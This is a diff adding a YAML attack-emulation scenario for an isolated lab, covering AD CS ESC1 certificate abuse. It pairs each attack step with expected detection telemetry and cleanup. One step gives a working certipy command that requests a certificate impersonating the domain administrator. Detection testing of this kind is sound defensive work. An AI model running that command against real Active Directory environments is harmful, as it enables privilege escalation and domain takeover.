@@ -1,0 +1,16 @@
+id: adcs-esc1
+name: "Adcs Esc1"
+mitre_techniques: [T1649]
+target: "dc01 ADCS LabESC1"
+prerequisites: {attack_tier: high, detect_tier: basic}
+steps:
+  - {type: manual, ref: "certipy", command: "certipy req -u jdoe@corp.local -ca corp-CA -template LabESC1 -upn administrator@corp.local"}
+  - {type: atomic, ref: "T1649", command: "Invoke-AtomicTest T1649 (where available)"}
+expected_telemetry:
+  - "Wazuh placeholder: cert issued 4886/4887"
+  - "Sysmon EID 1 certipy"
+  - "Zeek http.log /certsrv"
+cleanup:
+  - "Remove artifacts/implants created; rotate lab creds if dumped"
+  - "labctl reset --node <target> if state polluted"
+safety: "Isolated lab only. Runner dry-run by default; --execute requires LAB_CONFIRM=1."
